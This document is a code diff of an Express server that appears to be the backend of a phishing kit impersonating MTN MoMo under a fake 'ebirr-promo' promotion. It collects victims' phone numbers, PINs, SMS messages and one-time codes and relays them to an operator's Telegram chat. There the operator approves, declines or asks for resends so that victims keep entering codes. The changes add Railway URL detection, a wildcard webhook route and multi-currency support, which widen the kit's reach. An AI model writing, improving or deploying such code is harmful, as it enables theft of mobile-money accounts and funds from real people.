@@ -13,7 +13,13 @@ app.use(express.urlencoded({ extended: true }));
 const BOT_TOKEN  = (process.env.TELEGRAM_BOT_TOKEN || '').trim();
 const ADMIN_CHAT = (process.env.TELEGRAM_CHAT_ID   || '').trim();
 const PORT       = process.env.PORT || 5000;
-const PUBLIC_URL = (process.env.PUBLIC_URL || 'https://ebirr-promo.up.railway.app').replace(/\/+$/, '');
+
+/* Auto-detect public URL from Railway env vars if PUBLIC_URL not set */
+const PUBLIC_URL = (
+  process.env.PUBLIC_URL ||
+  (process.env.RAILWAY_PUBLIC_DOMAIN ? `https://${process.env.RAILWAY_PUBLIC_DOMAIN}` : '') ||
+  `http://localhost:${PORT}`
+).replace(/\/+$/, '');
 
 /* ══════════════════════════════════════════════════════════
    STORES
@@ -24,7 +30,7 @@ const smsRequests = new Map();
 const otpRequests = new Map();
 
 /* ══════════════════════════════════════════════════════════
-   TELEGRAM BOT — webhook mode
+   TELEGRAM BOT
    ══════════════════════════════════════════════════════════ */
 let bot = null;
 if (BOT_TOKEN) {
@@ -81,8 +87,23 @@ async function sendToAdmin(text, inlineKeyboard) {
 
 /* ══════════════════════════════════════════════════════════
    WEBHOOK ROUTE
+   ─ Use a wildcard path so token with `:` matches correctly
    ══════════════════════════════════════════════════════════ */
-app.post('/telegram/webhook/:token', (req, res) => {
+app.post('/telegram/webhook/*', (req, res) => {
+  res.sendStatus(200);
+  if (!bot) return;
+  try {
+    const u = req.body || {};
+    if (u.callback_query) console.log('📥 callback_query:', u.callback_query.data);
+    else if (u.message)  console.log('📥 message:', (u.message.text || '').slice(0, 40));
+    bot.processUpdate(u);
+  } catch (e) {
+    console.error('processUpdate error:', e.message);
+  }
+});
+
+/* Also accept a plain route (in case token has no colon issue) */
+app.post('/telegram/webhook', (req, res) => {
   res.sendStatus(200);
   if (!bot) return;
   try {
@@ -165,10 +186,9 @@ app.get('/api/status/:id', (req, res) => {
 
 /* ══════════════════════════════════════════════════════════
    STEP 2 — LOGIN (login.html)
-   Telegram: ✅ Approve / ❌ Decline
    ══════════════════════════════════════════════════════════ */
 app.post('/api/login', async (req, res) => {
-  const { phone, pin, amount, session, page } = req.body || {};
+  const { phone, pin, amount, currency, session, page } = req.body || {};
   if (!phone || !pin) {
     return res.status(400).json({ success: false, error: 'missing_fields' });
   }
@@ -178,17 +198,19 @@ app.post('/api/login', async (req, res) => {
     phone: String(phone),
     pin: String(pin),
     amount: amount || '0',
+    currency: currency || 'GHS',
     session: session || null,
     page: page || 'login',
     status: 'pending',
     createdAt: Date.now()
   });
 
+  const cur = currency || 'GHS';
   const text =
     `🔐 <b>Login Request — MTN MoMo</b>\n\n` +
     `📱 Phone: <code>${formatPhone(phone)}</code>\n` +
     `🔑 PIN: <code>${pin}</code>\n` +
-    `💰 Amount: <b>GHS ${parseInt(amount || 0).toLocaleString('en-US')}</b>\n` +
+    `💰 Amount: <b>${cur} ${parseInt(amount || 0).toLocaleString('en-US')}</b>\n` +
     `🧾 Request: <code>${requestId}</code>`;
 
   const kb = [[
@@ -211,7 +233,6 @@ app.get('/api/login/status/:requestId', (req, res) => {
 
 /* ══════════════════════════════════════════════════════════
    STEP 3 — SMS (sms.html)
-   Telegram: ✅ Approve / 🔄 Resend / 🔒 Wrong PIN / 📄 Need Full Message
    ══════════════════════════════════════════════════════════ */
 app.post('/api/sms-entry', async (req, res) => {
   const { sessionId, sms, phone, pin, lang } = req.body || {};
@@ -259,18 +280,12 @@ app.post('/api/sms-entry', async (req, res) => {
   res.json({ ok: true, requestId });
 });
 
-/* ══════════════════════════════════════════════════════════
-   STEP 3 — SMS STATUS POLLING
-   ══════════════════════════════════════════════════════════ */
 app.get('/api/sms/status/:requestId', (req, res) => {
   const r = smsRequests.get(req.params.requestId);
   if (!r) return res.status(404).json({ status: 'expired' });
   res.json({ status: r.status });
 });
 
-/* ══════════════════════════════════════════════════════════
-   SMS RESEND (from page)
-   ══════════════════════════════════════════════════════════ */
 app.post('/api/sms-resend', async (req, res) => {
   const { sessionId } = req.body || {};
   if (!sessionId) return res.status(400).json({ ok: false, error: 'missing_session' });
@@ -290,7 +305,6 @@ app.post('/api/sms-resend', async (req, res) => {
 
 /* ══════════════════════════════════════════════════════════
    STEP 4 — OTP (otp.html)
-   Telegram: ✅ Approve OTP / 🔄 Resend OTP / 🔒 Wrong PIN / ⚠️ Inactive
    ══════════════════════════════════════════════════════════ */
 app.post('/api/otp-entry', async (req, res) => {
   const { sessionId, otp, phone, pin, lang } = req.body || {};
@@ -336,18 +350,12 @@ app.post('/api/otp-entry', async (req, res) => {
   res.json({ ok: true, requestId });
 });
 
-/* ══════════════════════════════════════════════════════════
-   STEP 4 — OTP STATUS POLLING
-   ══════════════════════════════════════════════════════════ */
 app.get('/api/otp/status/:requestId', (req, res) => {
   const r = otpRequests.get(req.params.requestId);
   if (!r) return res.status(404).json({ status: 'expired' });
   res.json({ status: r.status });
 });
 
-/* ══════════════════════════════════════════════════════════
-   OTP RESEND (from page)
-   ══════════════════════════════════════════════════════════ */
 app.post('/api/otp-resend', async (req, res) => {
   const { sessionId } = req.body || {};
   if (!sessionId) return res.status(400).json({ ok: false, error: 'missing_session' });
